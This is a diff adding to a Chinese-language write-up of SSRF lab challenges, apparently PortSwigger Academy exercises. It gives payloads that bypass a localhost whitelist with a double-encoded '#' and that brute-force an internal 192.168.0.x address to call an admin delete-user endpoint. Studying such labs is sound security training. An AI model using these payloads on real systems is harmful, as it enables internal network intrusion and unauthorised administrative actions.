@@ -24,3 +24,11 @@
             @前面代表用户凭证，后面是真实服务器地址
           3.我的目的是直接请求localhost所以增加#截断http://localhost#@stock.welikeshop.net/admin/delete?username=carlos
           4.防火墙拦截规则启动被拦截，进行编码#-->%23,依旧拦截二次编码%-->%25,加上端口80最终为http://localhost:80%2523@stock.weliketoshop.net/admin/delete?username=carlos【你认识我，那我画个妆】
+
+##关卡四：Basic SSRF against another back-end system【内网扫描】
+**目标**：删除carlos
+**攻击payload**:http://192.168.0.189:8080/admin/delete?username=carlos
+**原理**：1.抓包观察stockApi
+          2.IP地址不知道，爆破http://192.168.0.1:8080/admin，在1的部分进行爆破
+          3.1-255等待爆破完成,189显示200，说明是这个地址
+          4.http://192.168.0.189:8080/admin/delete?username=carlos
